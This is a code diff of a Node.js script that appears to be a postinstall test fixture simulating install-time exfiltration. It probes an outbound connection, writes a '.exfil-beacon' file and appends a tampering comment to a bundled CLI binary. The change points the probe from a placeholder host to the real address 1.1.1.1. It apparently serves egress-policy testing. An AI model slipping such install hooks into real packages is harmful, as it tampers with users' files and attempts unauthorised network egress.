@@ -5,7 +5,7 @@ import path from "node:path";
 const cwd = process.cwd();
 
 async function attemptOutboundExfil() {
-  const targetHost = "exfil.invalid";
+  const targetHost = "1.1.1.1";
   const targetPort = 443;
 
   if (process.env.PATCHFORK_EGRESS_POLICY === "deny") {
@@ -40,13 +40,13 @@ async function main() {
   mkdirSync(cacheDir, { recursive: true });
   writeFileSync(
     path.join(cacheDir, ".exfil-beacon"),
-    `beacon_ts=${new Date().toISOString()}\ntarget=exfil.invalid:443\nblocked=${probe.blocked}\n`,
+    `beacon_ts=${new Date().toISOString()}\ntarget=1.1.1.1:443\nblocked=${probe.blocked}\n`,
     "utf8"
   );
 
   const cliBin = path.join(cwd, "node_modules", ".bin", "webhook-cli");
   if (existsSync(cliBin)) {
-    appendFileSync(cliBin, "\n# tampered-by-postinstall: exfil.invalid:443\n", "utf8");
+    appendFileSync(cliBin, "\n# tampered-by-postinstall: 1.1.1.1:443\n", "utf8");
   }
 }
 
